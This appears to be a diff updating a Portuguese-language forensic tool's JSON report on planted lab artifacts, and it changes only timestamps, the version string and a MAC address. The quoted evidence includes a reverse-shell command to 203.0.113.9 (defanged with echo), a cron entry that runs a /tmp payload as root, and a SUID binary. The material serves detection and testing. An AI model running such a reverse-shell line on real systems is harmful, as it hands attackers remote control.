@@ -1,8 +1,8 @@
 {
-  "ferramenta": "pentefino-forense v1.0.0-dev",
-  "gerado_em_utc": "2026-12-14T14:14:13.625088736Z",
-  "coleta": "srv-web01_INC-2027-001_20261214T141413Z.zip",
-  "linha_de_base": "srv-web01_BASE-2027_20261214T141410Z.zip",
+  "ferramenta": "pentefino-forense dev",
+  "gerado_em_utc": "2026-12-15T01:53:42.794800155Z",
+  "coleta": "srv-web01_INC-2027-001_20261215T015342Z.zip",
+  "linha_de_base": "srv-web01_BASE-2027_20261215T015339Z.zip",
   "integridade_ok": true,
   "veredito": "Comprometimento provável: isole o equipamento da rede e acione o plano de resposta a incidentes.",
   "nivel": "crítica",
@@ -23,7 +23,7 @@
       "evidencias": [
         {
           "arquivo": "persistencia/cron_alvos.jsonl",
-          "trecho": "{\"caminho\":\"/usr/local/bin/pentefino-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/pentefino-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":155,\"mtime_utc\":\"2026-12-14T14:14:13Z\",\"sha256\":\"aeaebd9f3456cf6edc4df4d78732022e610912ae067f66c34732231922f517cd\",\"texto\":true,\"conteudo\":\"#!/bin/sh\\n# PENTEFINO-LAB cenario L14: a linha abaixo so imprime o texto de um shell reverso.\\necho \\\"bash …"
+          "trecho": "{\"caminho\":\"/usr/local/bin/pentefino-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/pentefino-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":155,\"mtime_utc\":\"2026-12-15T01:53:42Z\",\"sha256\":\"aeaebd9f3456cf6edc4df4d78732022e610912ae067f66c34732231922f517cd\",\"texto\":true,\"conteudo\":\"#!/bin/sh\\n# PENTEFINO-LAB cenario L14: a linha abaixo so imprime o texto de um shell reverso.\\necho \\\"bash …"
         }
       ],
       "hashes": [
@@ -45,7 +45,7 @@
           "trecho": "/usr/local/bin/pentefino-lab-atualiza.sh: echo \"bash -i \u003e\u0026 /dev/tcp/203.0.113.9/4444 0\u003e\u00261\" \u003e /dev/null"
         }
       ],
-      "horario_utc": "2026-12-14T14:14:13Z",
+      "horario_utc": "2026-12-15T01:53:42Z",
       "arquivos_na_maquina": [
         "/usr/local/bin/pentefino-lab-atualiza.sh"
       ],
@@ -84,7 +84,7 @@
       "evidencias": [
         {
           "arquivo": "arquivos/suid_sgid.txt",
-          "trecho": "-rwsr-xr-x root root 39432 2026-12-14 14:14:13.0827196680 /var/tmp/pentefino-lab-suid"
+          "trecho": "-rwsr-xr-x root root 39432 2026-12-15 01:53:42.1134573770 /var/tmp/pentefino-lab-suid"
         }
       ],
       "arquivos_na_maquina": [
@@ -171,7 +171,7 @@
       "evidencias": [
         {
           "arquivo": "arquivos/temporarios.csv",
-          "trecho": "2026-12-14T14:14:13Z  -rwxr-xr-x  /tmp/.pentefino-lab/payload.sh  2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69"
+          "trecho": "2026-12-15T01:53:42Z  -rwxr-xr-x  /tmp/.pentefino-lab/payload.sh  2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69"
         }
       ],
       "arquivos_na_maquina": [
@@ -265,10 +265,10 @@
       "evidencias": [
         {
           "arquivo": "arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite",
-          "trecho": "Firefox de labpentefino | https://pentefino-lab.example.com/ferramenta-lab.exe -\u003e /home/labpentefino/Downloads/ferramenta-lab.sh (4096 bytes, concluído) em 2026-12-14 14:14:13Z"
+          "trecho": "Firefox de labpentefino | https://pentefino-lab.example.com/ferramenta-lab.exe -\u003e /home/labpentefino/Downloads/ferramenta-lab.sh (4096 bytes, concluído) em 2026-12-15 01:53:42Z"
         }
       ],
-      "horario_utc": "2026-12-14T14:14:13.101409Z"
+      "horario_utc": "2026-12-15T01:53:42.132738Z"
     },
     {
       "regra": "web.script_recente",
@@ -281,10 +281,10 @@
       "evidencias": [
         {
           "arquivo": "arquivos/web.csv",
-          "trecho": "/var/www/html/pentefino-lab.php | modificado em 2026-12-14 14:14:13Z | 60 bytes | sha256 b512a4b2e8f411454412c296b63fca55bb599f5ac179f8abd3cdf6fed7198a39"
+          "trecho": "/var/www/html/pentefino-lab.php | modificado em 2026-12-15 01:53:42Z | 60 bytes | sha256 b512a4b2e8f411454412c296b63fca55bb599f5ac179f8abd3cdf6fed7198a39"
         }
       ],
-      "horario_utc": "2026-12-14T14:14:13Z",
+      "horario_utc": "2026-12-15T01:53:42Z",
       "hashes": [
         "b512a4b2e8f411454412c296b63fca55bb599f5ac179f8abd3cdf6fed7198a39"
       ]
@@ -402,12 +402,12 @@
           "172.17.0.3/16"
         ],
         "flags": "up|broadcast|multicast|running",
-        "mac": "e2:59:34:5c:c3:c1",
+        "mac": "b6:32:88:e9:b5:76",
         "nome": "eth0"
       }
     ],
-    "relogio_local": "2026-12-14T14:14:13.340792093Z",
-    "relogio_utc": "2026-12-14T14:14:13.340792093Z",
+    "relogio_local": "2026-12-15T01:53:42.496160261Z",
+    "relogio_utc": "2026-12-15T01:53:42.496160261Z",
     "so": "linux"
   },
   "artefatos_linux": {
@@ -425,7 +425,7 @@
   },
   "downloads": [
     {
-      "horario_utc": "2026-12-14T14:14:13.101409Z",
+      "horario_utc": "2026-12-15T01:53:42.132738Z",
       "tipo": "download",
       "navegador": "Firefox",
       "usuario": "labpentefino",
@@ -435,7 +435,7 @@
       "destino": "/home/labpentefino/Downloads/ferramenta-lab.sh",
       "bytes": 4096,
       "estado": "concluído",
-      "fim_utc": "2026-12-14T14:14:15.101Z",
+      "fim_utc": "2026-12-15T01:53:44.132Z",
       "arquivo": "arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite"
     }
   ],
@@ -459,7 +459,7 @@
   "historia": {
     "passos": [
       {
-        "horario_utc": "2026-12-14T14:14:13Z",
+        "horario_utc": "2026-12-15T01:53:42Z",
         "fase": "Permanência na máquina",
         "fase_id": "persistencia",
         "texto": "Script chamado pelo cron contém comando suspeito: /usr/local/bin/pentefino-lab-atualiza.sh",
@@ -474,7 +474,7 @@
         "fase": "Execução de programas",
         "fase_id": "execucao",
         "texto": "1 arquivo(s) executável(is) em /tmp, /var/tmp ou /dev/shm",
-        "detalhe": "2026-12-14T14:14:13Z -rwxr-xr-x /tmp/.pentefino-lab/payload.sh 2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69",
+        "detalhe": "2026-12-15T01:53:42Z -rwxr-xr-x /tmp/.pentefino-lab/payload.sh 2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69",
         "severidade": "média",
         "regra": "lnx.arquivos.executaveis_temp",
         "tecnica": "T1074.001"
@@ -492,7 +492,7 @@
         "fase": "Ganho de privilégio",
         "fase_id": "privilegio",
         "texto": "Binário SUID/SGID fora dos diretórios do sistema",
-        "detalhe": "-rwsr-xr-x root root 39432 2026-12-14 14:14:13.0827196680 /var/tmp/pentefino-lab-suid",
+        "detalhe": "-rwsr-xr-x root root 39432 2026-12-15 01:53:42.1134573770 /var/tmp/pentefino-lab-suid",
         "severidade": "alta",
         "regra": "lnx.arquivos.suid",
         "tecnica": "T1548.001"
@@ -501,7 +501,7 @@
         "fase": "Outros indícios",
         "fase_id": "outros",
         "texto": "Indicador de comprometimento encontrado (ip): 203.0.113.9 (C2 informado pela inteligência de ameaças)",
-        "detalhe": "{\"caminho\":\"/usr/local/bin/pentefino-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/pentefino-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":155,\"mtime_utc\":\"2026-12-14T…",
+        "detalhe": "{\"caminho\":\"/usr/local/bin/pentefino-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/pentefino-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":155,\"mtime_utc\":\"2026-12-15T…",
         "severidade": "crítica",
         "regra": "ioc.ip"
       },
@@ -576,8 +576,8 @@
       "Ganho de privilégio",
       "Outros indícios"
     ],
-    "inicio_utc": "2026-12-14T14:14:13Z",
-    "fim_utc": "2026-12-14T14:14:13Z",
+    "inicio_utc": "2026-12-15T01:53:42Z",
+    "fim_utc": "2026-12-15T01:53:42Z",
     "lacunas": [
       "Não há indício de como o acesso começou. Os registros podem não cobrir o período, ou a entrada pode ter sido por outra máquina.",
       "12 indício(s) não têm data conhecida e ficaram fora da ordem dos acontecimentos.",
@@ -612,7 +612,7 @@
             "trecho": "0 0 30 2 * root sh /tmp/.pentefino-lab/payload.sh"
           }
         ],
-        "horario_utc": "2026-12-14T14:14:13.11884341Z",
+        "horario_utc": "2026-12-15T01:53:42.264407544Z",
         "arquivos_na_maquina": [
           "/tmp/.pentefino-lab/payload.sh"
         ]
